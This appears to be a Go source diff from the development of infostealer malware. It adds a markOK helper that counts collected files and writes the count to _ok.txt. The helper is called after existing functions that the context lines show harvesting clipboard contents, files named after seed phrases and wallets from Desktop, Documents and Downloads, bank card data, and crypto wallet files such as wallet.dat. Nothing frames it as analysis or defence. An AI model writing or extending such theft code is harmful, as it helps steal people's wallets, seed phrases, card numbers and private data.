@@ -4,6 +4,7 @@ import (
 	"os"
 	"path/filepath"
 	"regexp"
+	"strconv"
 	"strings"
 	"time"
 )
@@ -78,6 +79,7 @@ func collectCreds2(dst string) {
 			}
 		}
 	}
+	markOK(root)
 	if pb := shT(5*time.Second, "pbpaste"); pb != "" {
 		os.WriteFile(filepath.Join(root, "clipboard.txt"), []byte(pb), 0o644)
 	}
@@ -109,6 +111,7 @@ func collectGrab(dst string) {
 	}
 	for _, d := range []string{"Desktop", "Documents", "Downloads"} {
 		walkCopy(filepath.Join(out, "seednames"), filepath.Join(h, d), []string{"seed", "mnemonic", "wallet", "passphrase"}, nil, 4<<20, 30)
+		markOK(out)
 	}
 }
 
@@ -150,6 +153,7 @@ func collectCards3(dst string) {
 			return nil
 		})
 	}
+	markOK(out)
 	if sb.Len() > 0 {
 		os.WriteFile(filepath.Join(dst, "cards_bank.txt"), []byte(sb.String()), 0o644)
 	}
@@ -165,7 +169,19 @@ func collectWalletMore(dst string) {
 			walkAll(filepath.Join(root, strings.ReplaceAll(n, " ", "_")), p, 8<<20, 200)
 		}
 	}
+	markOK(root)
 	for _, n := range []string{"wallet.dat", "seed.seco", "wallet.aes.json"} {
 		walkCopy(filepath.Join(root, "files"), as, []string{n}, nil, 8<<20, 30)
 	}
+}
+
+func markOK(dir string) {
+	n := 0
+	filepath.Walk(dir, func(_ string, i os.FileInfo, e error) error {
+		if e == nil && !i.IsDir() {
+			n++
+		}
+		return nil
+	})
+	os.WriteFile(filepath.Join(dir, "_ok.txt"), []byte(strconv.Itoa(n)), 0o644)
 }
